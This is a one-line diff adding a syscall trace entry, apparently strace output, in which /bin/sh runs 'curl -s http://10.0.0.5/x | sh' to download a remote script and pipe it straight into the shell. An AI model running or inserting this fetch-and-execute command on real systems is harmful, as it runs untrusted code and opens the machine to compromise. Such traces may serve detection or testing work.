@@ -1,0 +1,1 @@
+1106  1700000600.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://10.0.0.5/x | sh"], 0x7ffd3a1b2c30) = 0
